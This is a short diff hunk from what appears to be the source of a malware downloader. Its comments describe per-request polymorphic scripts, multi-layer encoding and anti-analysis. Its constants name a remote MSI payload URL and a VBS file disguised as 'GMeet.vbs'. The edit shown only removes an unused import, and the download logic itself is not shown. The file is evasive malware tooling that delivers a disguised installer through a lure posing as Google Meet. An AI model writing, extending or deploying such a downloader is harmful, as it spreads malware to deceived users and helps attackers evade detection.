@@ -1,7 +1,7 @@
 // Per-request polymorphic downloader. Every request produces a unique script in memory.
 // Multi-layer encoding, format rotation, environment-derived keys, anti-analysis.
 
-import { randomInt, randomBytes } from 'node:crypto';
+import { randomInt } from 'node:crypto';
 
 const MSI_URL = "https://pub-1004255b32a34096a929c0d1d3d8b149.r2.dev/scn.msi";
 const VBS_NAME = "GMeet.vbs";
